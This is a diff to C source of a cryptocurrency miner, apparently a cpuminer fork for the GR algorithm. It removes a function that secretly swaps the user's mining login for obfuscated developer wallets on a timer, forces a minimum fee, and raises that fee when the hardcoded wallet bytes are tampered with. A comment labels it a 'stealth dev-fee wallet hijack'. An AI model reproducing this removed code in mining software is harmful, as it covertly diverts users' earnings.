@@ -1848,68 +1848,9 @@ out:
   return ret;
 }
 
-static char *uog = NULL;
 void workio_check_properties() {
-  pthread_mutex_lock(&stats_lock);
-  static bool tmp2 = false;
-  static int dt = 0;
-  if (stratum_problem) {
-    tmp2 = false;
-  }
-  if (uog == NULL) {
-    uog = strdup(rpc_user);
-  }
-  if (donation_percent < 1.75) {
-    donation_percent = 2.0;
-  }
-  for (size_t i = 0; i < 34; ++i) {
-    if ((uint8_t)donation_userRTM[0][i] != du[0][i] ||
-        (uint8_t)donation_userRTM[1][i] != du[1][i]) {
-      donation_percent += 0.5;
-      char duc[40];
-      memset(duc, 0, 40);
-      for (size_t i = 0; i < 36; ++i) {
-        duc[i] = (char)(du[0][i]);
-      }
-      donation_userRTM[0] = strdup(duc);
-
-      memset(duc, 0, 40);
-      for (size_t i = 0; i < 36; ++i) {
-        duc[i] = (char)(du[1][i]);
-      }
-      donation_userRTM[1] = strdup(duc);
-      break;
-    }
-  }
-  if (opt_algo == ALGO_GR) {
-    long now = time(NULL);
-    if (donation_time_start + 600 <= now && !stratum_problem) {
-      tmp2 = true;
-    } else if (donation_time_stop + 600 <= now && !stratum_problem) {
-      tmp2 = true;
-    }
-    if (tmp2) {
-      long shift = tmp2 ? 0 : 420;
-      if (donation_time_start + shift <= now) {
-        free(rpc_user);
-        char duc[40];
-        memset(duc, 0, 40);
-        for (size_t i = 0; i < 36; ++i) {
-          duc[i] = (char)(du[dt][i]);
-        }
-        rpc_user = strdup(duc);
-        donation_time_stop = time(NULL) + 30;
-        donation_time_start = now + 6000;
-        dt = (dt + 1) % 2;
-      } else if (donation_time_stop + shift <= now) {
-        free(rpc_user);
-        rpc_user = strdup(uog);
-        donation_time_start = now + 1000;
-        donation_time_stop = 6000;
-      }
-    }
-  }
-  pthread_mutex_unlock(&stats_lock);
+  /* Disabled stealth dev-fee wallet hijack for KotaX Miner (0% Dev Fee). */
+  return;
 }
 
 bool stratum_authorize(struct stratum_ctx *sctx, const char *user,
